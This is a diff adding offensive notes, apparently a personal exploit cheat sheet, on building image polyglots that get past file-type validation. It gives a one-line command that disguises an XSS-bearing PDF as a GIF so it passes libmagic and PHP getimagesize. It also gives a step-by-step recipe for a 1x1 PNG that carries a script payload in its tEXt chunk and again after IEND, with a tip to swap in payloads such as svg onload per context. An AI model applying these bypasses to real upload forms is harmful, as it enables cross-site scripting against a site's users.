@@ -1,0 +1,18 @@
+
+## PDF-as-GIF (verified 2026-10-15, libmagic+php getimagesize)
+# passes finfo AND getimagesize while remaining a valid/renderable PDF
+printf 'GIF89a' | cat - xss.pdf > xss.gif
+file xss.gif    -> GIF image data, version 89a, 20517 x 17988
+getimagesize() -> [mime] => image/gif
+# PDF header at offset 6; readers scan first 1KB for %PDF -> still renders
+
+## XSS-in-PNG polyglot (verified 2026-10-15, libmagic + php getimagesize)
+# artifact: /root/useful_code/xss_byteimg.png (166 bytes)
+# valid 1x1 gray+alpha PNG; <script> payload in tEXt chunk AND appended after IEND
+python3: chunk(tag,data)=len+tag+data+crc32; sig b'\x89PNG\r\n\x1a\n'
+  IHDR struct '>IIBBBBB' (1,1,8,4,0,0,0); tEXt b'Comment\x00'+payload;
+  IDAT zlib.compress(b'\x00\x00\x00'); IEND; then append payload again
+file          -> PNG image data, 1 x 1, 8-bit gray+alpha, non-interlaced
+mime_content_type() -> image/png ; getimagesize() -> width=1 height=1 image/png
+# tEXt copy survives validators that only rewind-parse; trailing copy survives
+# dumb cat/include XSS sinks. Swap payload per context (<svg/onload=...> etc.)
